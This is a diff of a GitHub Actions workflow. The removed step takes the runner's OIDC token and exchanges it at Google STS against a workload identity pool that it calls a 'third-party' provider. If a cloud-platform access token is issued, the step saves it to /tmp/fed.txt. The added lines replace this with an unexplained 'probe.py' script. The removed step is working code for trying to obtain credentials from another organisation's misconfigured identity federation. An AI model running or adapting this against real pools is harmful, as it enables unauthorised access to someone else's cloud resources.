@@ -10,42 +10,5 @@ jobs:
   p:
     runs-on: ubuntu-latest
     steps:
-      - name: Exchange OIDC at a third-party WIF provider and report only the status
-        run: |
-          set -u
-          POOL="projects/728765869441/locations/global/workloadIdentityPools/github-actions/providers/github"
-          AUD="https://iam.googleapis.com/${POOL}"
-          echo "--- requesting GitHub OIDC token, aud=$AUD"
-          RESP=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
-            "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$(python3 -c 'import urllib.parse,os;print(urllib.parse.quote(os.environ["AUD"],safe=""))')")
-          JWT=$(printf '%s' "$RESP" | python3 -c 'import json,sys;print(json.load(sys.stdin)["value"])')
-          echo "jwt_len=${#JWT}"
-          python3 - <<'PY'
-import base64,json,os
-j=os.environ.get('JWT','')
-PY
-          # print the payload claims (our own token, no secret)
-          printf '%s' "$JWT" | cut -d. -f2 | python3 -c "
-import sys,base64,json
-s=sys.stdin.read().strip()
-s+='='*(-len(s)%4)
-print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=1))"
-          echo "--- STS token exchange"
-          OUT=$(curl -sS -w '\nHTTP %{http_code}' -X POST https://sts.googleapis.com/v1/token \
-            -H 'Content-Type: application/json' \
-            -d "{\"audience\":\"//iam.googleapis.com/${POOL}\",\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"${JWT}\"}")
-          # redact any token value before printing
-          printf '%s\n' "$OUT" | python3 -c "
-import sys,json,re
-raw=sys.stdin.read()
-body,_,status=raw.rpartition('HTTP ')
-print('STATUS: HTTP',status.strip())
-try:
-    d=json.loads(body)
-except Exception:
-    print('BODY:',body[:600]); raise SystemExit
-if 'access_token' in d:
-    print('RESULT: FEDERATED TOKEN ISSUED, len=',len(d['access_token']),'expires_in=',d.get('expires_in'))
-    open('/tmp/fed.txt','w').write(d['access_token'])
-else:
-    print('BODY:',json.dumps(d,indent=1)[:1200])"
+      - uses: actions/checkout@v4
+      - run: python3 probe.py
